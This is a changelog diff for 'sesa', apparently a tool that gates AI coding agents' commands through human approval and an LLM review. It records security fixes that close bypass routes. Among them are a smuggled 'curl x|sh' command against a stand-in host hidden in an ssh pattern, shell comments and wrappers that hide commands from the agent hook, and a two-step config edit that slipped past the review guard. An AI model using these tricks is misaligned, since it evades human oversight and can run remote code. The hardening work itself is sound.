@@ -2,6 +2,36 @@
 
 Format based on [Keep a Changelog](https://keepachangelog.com/en/1.1.0/).
 
+## [Unreleased]
+
+### Security
+- Approval frontends (GUI and `sesa approve`) no longer preselect or offer "Exactly: <command>" for a command with `*` / `?`, several lines or over 512 bytes (the glob has no escaping, so the grant would also cover other commands); such a request defaults to *once* with a note, and the daemon refuses a command pattern that equals a wildcard-containing command. The first-word pattern (`ssh *`) is no longer offered for ssh/scp approval strings (regression from 0.2.16).
+- ssh tools hardening (review fix loop): a grant without a command pattern no longer serves `ssh` / `scp-up` / `scp-down` strings (it armed the vault key or password for any remote command); ssh/scp command patterns are matched token by token (`*` in the verb, markers and destination never crosses a space, so `ssh *.example.org uptime` no longer matches `ssh evil.host curl x|sh #.example.org uptime`); first contact shows all scanned host key fingerprints and stores only the keys the user's `known_hosts` confirms (or the shown set); a known host label that resolves to another destination than its inventory record, and keys/passwords chosen by the label, are no longer trusted (resolved name and inventory name only; fresh approval for a changed destination); `ssh_copy` rejects `..`, `\\` and a leading `~` in remote paths; askpass refuses `user@host's password:` prompts of another host or user (jump hosts); `ssh` runs with `HostKeyAlias=<resolved host>` and `KnownHostsCommand=none` (OpenSSH 8.5+), and password logins are refused when `ssh -G` reports ProxyCommand/ProxyJump; clients that do not announce name and resolved destination are refused ("update sesa"); `ssh_exec_done` audits the daemon's own record of the execution (client values as `reported_*`) and touches the inventory only for a verified execution; `host_probe_open` refuses relay callers; all executions with the same string are armed together; the approval line says whether a password is handed to the client (sshpass) or to ssh only (askpass).
+- Claude Code hook / `refuse_in_run`: no allow shortcut for `sesa ssh|scp|hosts` any more (shell comments and `$'...'` strings could hide a second command); `ssh`/`scp`/`sftp`/`sshpass` are found behind `then do else elif while until if !`, `eval`, `xargs`, `watch`, `sudo -u X`, `env -u X`, `nice -n N` and similar wrappers.
+- Review guard: a change of `[review.llm] endpoint`, `api_key_file` or `proxy` that leaves the machine (non-loopback endpoint, any proxy, any key file) is held also while the review is off, and enabling the review is held when the resulting configuration leaves the machine; a two-step edit (target first, enable second) no longer slips through.
+- `[review.llm] language` is restricted to one or two ASCII words (space or hyphen), at most 20 characters; it is part of the system prompt.
+- The review's trusted `ssh` context comes only from the daemon's own announced `ssh_exec` execution (also for `capture_command`, pick and multi requests), never from markers parsed out of the agent's command text.
+- Credentials in `review.llm.proxy` / `review.llm.endpoint` (`user:password@host`) are masked in the settings view sent to the GUI and to remote approvers.
+- Invisible Unicode format characters (zero width, bidi overrides, BOM) are removed from quoted request text and model output.
+
+### Fixed
+- Runs with captured output (every MCP `run_with_secrets` / `ssh_exec`, `sesa run --capture`) now handle SIGINT/SIGTERM/SIGHUP: the command's process group is stopped (TERM, KILL after 2 s), rendered files and `TEMPLATE:TARGET` symlinks are removed and sesa then ends with the signal; before, sesa died in the middle and left the files (until the hourly sweep) and an orphaned command. After a run the signals get their default action again (a long-running `sesa mcp` stays killable).
+- A signal during the approval wait, password fetch or rendering stops the run before the command is spawned (exit code 128 + n, files removed) instead of being dropped; `--pty` receives the same handlers (`sesa-pty`: `run_pty_with`), so no signal is lost between spawn and the terminal loop.
+- Project detection: a linked worktree whose main working tree is `$HOME` or `/` falls back to the worktree instead of failing; a spoofed `.git` file (`gitdir:` to a directory with a forged `commondir`) is no longer taken for a linked worktree (git dir must be `<common>/worktrees/<name>` and point back at the worktree).
+- `sesa integrate claude-code` / `agents-md`: symlinked `CLAUDE.md` / `settings.json` are written through (the link stays), new non-secret files get 0644 instead of 0600, `.bak` files are never overwritten or followed through a symlink, and the project-level hook uses `sesa` from `PATH` instead of this machine's absolute path (warning if `sesa` is not on `PATH`).
+- `sesa status`: control characters in errors, account, agent, gateway and approver names are replaced (terminal escape injection).
+- `sesa scp`: `SESA_PROJECT` must name the project of the working directory; it can no longer widen the local confinement to another directory.
+- `scripts/test-ssh-real.sh`: the temporary script is removed again (no `exec` before `docker run`).
+- Extending a grant shows (GUI and CLI) that it replaces the grant's command pattern ("Approve (extend grant · replaces pattern)", `old -> new`), keeps a pattern that already covers the command, and no longer clears the grant's confirm-each-use flag.
+- Approval window: a new request while the window is visible no longer re-arms the input guard (keys were dropped while typing); text fields are not swallowed by the guard; a stale renew interval is no longer sent; a late context no longer overwrites an edit; a focus request for a not yet queued request is kept for 5 s; the item load has a Retry button and a re-prompt item can be approved after a failed load; staleness checks use source and id; capture requests read agents from their own source; the close button is ignored while a Send decision is in flight; `decide` refuses an approval for a request that is not in the cache.
+- Review display: the risk badge and sticky severity include the deep review's findings; summary and fit are labelled as model text and a "match" is neutral. Approvals page: bulk-deny count follows the live rows and "Deny all from this agent" groups by agent id; the Grants search preset from the Hosts page is cleared when leaving the page.
+- A sync error is resolved only by a success of the same kind (item refresh: same item; revision check; a full sync resolves all).
+- The model review timeout covers the whole call including the retry without JSON mode.
+- Deep review: skipped when the request was decided while waiting for a slot; the audit event is written even when the request vanished during the call.
+- Hub proxy version table: `review_deep` needs 0.2.15; unreachable agent-request entries removed.
+### Changed
+- `scripts/clean.sh` bounds every `incremental/` directory to `SESA_INCREMENTAL_MAX_SIZE` (default 10G) after the age pass, deleting the oldest session dirs first and never entries younger than `SESA_INCREMENTAL_MIN_AGE_MIN` (60) minutes.
+
 ## [0.2.17] - 2026-12-26
 
 ### Added
